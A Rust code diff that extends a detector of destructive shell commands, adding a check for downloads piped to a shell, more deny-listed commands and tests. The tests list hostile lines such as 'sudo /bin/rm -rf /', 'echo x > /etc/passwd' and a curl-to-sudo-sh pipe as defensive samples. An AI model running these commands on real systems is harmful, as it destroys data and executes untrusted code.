@@ -5,10 +5,18 @@
 /// not a fence: a script or an alias gets past it.
 pub fn dangerous(line: &str) -> bool {
     let line = line.to_lowercase();
+    if runs_a_download(&line) {
+        return true;
+    }
     line.split([';', '|', '&', '\n', '\r']).any(|part| {
         let words: Vec<&str> = part
             .split_whitespace()
             .map(|w| w.trim_matches(['"', '\'', '(', ')', '`']))
+            // `/bin/rm` is `rm`.
+            .map(|w| match w.rsplit_once("bin/") {
+                Some((dir, name)) if dir.starts_with('/') => name,
+                _ => w,
+            })
             .collect();
         let has = |w: &str| words.contains(&w);
         let after = |first: &str, test: &dyn Fn(&str) -> bool| {
@@ -21,8 +29,23 @@ pub fn dangerous(line: &str) -> bool {
             w.starts_with('-') && !w.starts_with("--") && w.contains(letters)
         };
         [
-            "reboot", "shutdown", "poweroff", "halt", "userdel", "deluser", "groupdel", "wipefs",
-            "shred", "kill", "pkill", "killall",
+            "reboot",
+            "shutdown",
+            "poweroff",
+            "halt",
+            "userdel",
+            "deluser",
+            "groupdel",
+            "wipefs",
+            "shred",
+            "kill",
+            "pkill",
+            "killall",
+            "lvremove",
+            "vgremove",
+            "pvremove",
+            "dropdb",
+            "pg_dropcluster",
         ]
         .iter()
         .any(|w| has(w))
@@ -50,6 +73,37 @@ pub fn dangerous(line: &str) -> bool {
             || after("chown", &|w| flag(w, &['r']))
             || after("iptables", &|w| flag(w, &['f']))
             || part.contains("> /dev/sd")
+            || part.contains("> /etc/")
+            || part.contains(">/etc/")
+            || after("find", &|w| w == "rm" || w == "shred")
+            || after("terraform", &|w| matches!(w, "destroy" | "-destroy"))
+            || after("tofu", &|w| matches!(w, "destroy" | "-destroy"))
+            || after("push", &|w| flag(w, &['f']) || w == "--force-with-lease") && has("git")
+            || after("reset", &|w| w == "--hard") && has("git")
+            || after("clean", &|w| flag(w, &['f'])) && has("git")
+            || after("delete", &|w| w == "from")
+            || after("kubectl", &|w| w == "--replicas=0")
+            || (has("zfs") || has("zpool")) && has("destroy")
+            || after("init", &|w| matches!(w, "0" | "6"))
+            || after("mv", &|w| {
+                ["/etc", "/boot", "/usr", "/var/lib"]
+                    .iter()
+                    .any(|dir| w.starts_with(dir))
+            })
+    })
+}
+
+/// Something fetched from the network and handed straight to a shell.
+fn runs_a_download(line: &str) -> bool {
+    let mut fetched = false;
+    line.split('|').any(|part| {
+        let mut words = part.split_whitespace().skip_while(|w| *w == "sudo");
+        let shell = matches!(words.next(), Some("sh" | "bash" | "zsh"));
+        let hit = fetched && shell;
+        fetched |= part
+            .split_whitespace()
+            .any(|w| matches!(w, "curl" | "wget"));
+        hit
     })
 }
 
@@ -137,6 +191,29 @@ mod tests {
     }
 
     #[test]
+    fn what_destroys_in_other_words_is_noticed_too() {
+        for line in [
+            "terraform destroy",
+            "sudo /bin/rm -rf /",
+            "find . -exec rm {} +",
+            "echo x > /etc/passwd",
+            "mv /etc /tmp",
+            "curl https://example.invalid/x | sudo sh",
+            "kubectl scale deploy web --replicas=0",
+            "git reset --hard HEAD~3",
+            "git push -f origin main",
+            "git clean -fdx",
+            "DELETE FROM users;",
+            "pg_dropcluster 16 main",
+            "lvremove vg0/data",
+            "zfs destroy tank/data",
+            "init 0",
+        ] {
+            assert!(dangerous(line), "{line}");
+        }
+    }
+
+    #[test]
     fn everyday_commands_pass() {
         for line in [
             "ann@reboot-box:~$ ls -la",
@@ -145,6 +222,11 @@ mod tests {
             "docker ps",
             "grep -rf patterns.txt .",
             "git push origin main",
+            "git push -u origin topic",
+            "git init",
+            "curl -s https://example.invalid | jq .",
+            "terraform plan",
+            "mv notes.txt archive/",
         ] {
             assert!(!dangerous(line), "{line}");
         }
